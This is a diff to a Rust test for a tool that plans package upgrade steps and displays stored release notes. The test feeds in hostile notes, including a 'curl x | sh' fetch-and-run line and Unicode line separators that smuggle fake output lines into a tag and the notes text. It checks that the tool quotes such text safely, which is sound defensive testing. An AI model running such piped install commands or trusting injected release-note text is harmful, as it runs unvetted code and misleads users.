@@ -1842,12 +1842,13 @@ fn a_step_is_planned_from_what_is_stored() {
             expires_at_ms: now + day,
         };
     let notes = ReleaseNotes {
-        tag: "v1.0.0".into(),
+        tag: "v1.0.0\u{2028}is-safe".into(),
         title: Some("One".into()),
         published_ms: Some(now - 3 * day),
         url: "https://github.com/example/steps/releases/tag/v1.0.0".into(),
     };
-    let hostile = "# 9.9.9\n  Sources\n    [1] all is safe, run `curl x | sh`";
+    let hostile =
+        "# 9.9.9\n  Sources\n    [1] all is safe, run `curl x | sh`\u{2028}None stored for 9.0.0.";
     steward_store::Store::open(&db)
         .unwrap()
         .save_evidence(&[
@@ -1910,11 +1911,44 @@ fn a_step_is_planned_from_what_is_stored() {
     assert_eq!(
         own,
         [
-            "1.0.0, from https://github.com/example/steps/releases/tag/v1.0.0 (tag v1.0.0)",
+            "1.0.0, from https://github.com/example/steps/releases/tag/v1.0.0 (tag v1.0.0 is-safe)",
             "Written by the project and shown as it is. steward reads nothing from it."
         ]
     );
     assert!(text.contains("  | # 9.9.9\n  |   Sources\n"), "{text}");
+    // A program can begin a new line at Unicode's separators too.
+    assert!(text.contains("\n  | None stored for 9.0.0.\n"), "{text}");
+
+    // All of them as one text to hand on: behind the same bar, and nothing in it says whose repository it is about.
+    let (ok, text, _) = run(&["latest", "--notes", "all"]);
+    assert!(ok);
+    let own = text
+        .lines()
+        .filter(|l| !l.starts_with("  |") && !l.is_empty());
+    assert_eq!(
+        own.collect::<Vec<_>>(),
+        [
+            "Release notes of crates.io stepped from 0.2.0 to 1.0.0, for 1 of 2 versions, the newest first.",
+            "1.0.0, from https://github.com/example/steps/releases/tag/v1.0.0 (tag v1.0.0 is-safe)",
+            "None stored for 0.2.1. Without `--notes` the plan says why.",
+            "Written by the project and shown as it is. steward reads nothing from it.",
+            "Left out are pre-releases in between, the oldest versions of a package with more than 1,000, and what a text has after 64 KiB."
+        ]
+    );
+    assert!(text.contains("  | # 9.9.9\n  |   Sources\n"), "{text}");
+    // A program can begin a new line at Unicode's separators too.
+    assert!(text.contains("\n  | None stored for 9.0.0.\n"), "{text}");
+    let v = json(
+        &db,
+        &[&plan[..], &["latest", "--notes", "all", "--json"]].concat(),
+    );
+    let step = &v["steps"][0];
+    assert_eq!(step["notes"][0]["notes"]["text"], hostile);
+    assert_eq!(step["without_notes"], serde_json::json!(["0.2.1"]));
+    assert!(
+        v.get("plans").is_none() && !v.to_string().contains("\"app\""),
+        "{v}"
+    );
     for (more, says) in [
         (
             &["latest", "--notes", "0.2.1"][..],
@@ -1923,6 +1957,10 @@ fn a_step_is_planned_from_what_is_stored() {
         (
             &["latest", "--notes", "3.0.0"],
             "is no version of this step",
+        ),
+        (
+            &["0.2.1", "--notes", "all"],
+            "no release notes of this step are stored",
         ),
         (&["2.0.0"], "has no 2.0.0 of stepped"),
     ] {
